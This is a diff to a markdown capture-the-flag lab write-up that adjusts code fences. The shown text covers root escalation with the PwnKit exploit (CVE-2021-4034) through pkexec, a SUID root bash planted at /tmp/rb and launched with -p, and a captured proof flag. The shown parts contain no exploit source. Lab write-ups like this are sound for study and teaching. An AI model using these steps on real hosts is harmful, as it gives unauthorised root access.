@@ -101,11 +101,12 @@ Saving to: '/tmp/PwnKit'
 
 [+] ROOT ACHIEVED!
 [*] own uid before=33 after=33
+```
 
 ## 🔐 Root Shell & Flag Verification
 Because a child process cannot change the parent shell's UID, the exploit leaves a SUID root bash at /tmp/rb. Launching it with -p preserves euid=0:
 
-text
+```text
 www-data@lab-pg-debian10-icmp-247-084:/tmp$ /tmp/rb -p
 rb-5.0# id
 uid=33(www-data) gid=33(www-data) euid=0(root) groups=33(www-data)
@@ -114,6 +115,7 @@ rb-5.0# ls
 proof.txt  set-net.sh
 rb-5.0# cat proof.txt
 e958c02eb1dccb61d57c1e46d28dda14
+```
 
 ## 📌 Notes
 Exploit used: CVE-2021-4034 (PwnKit) via /usr/bin/pkexec.
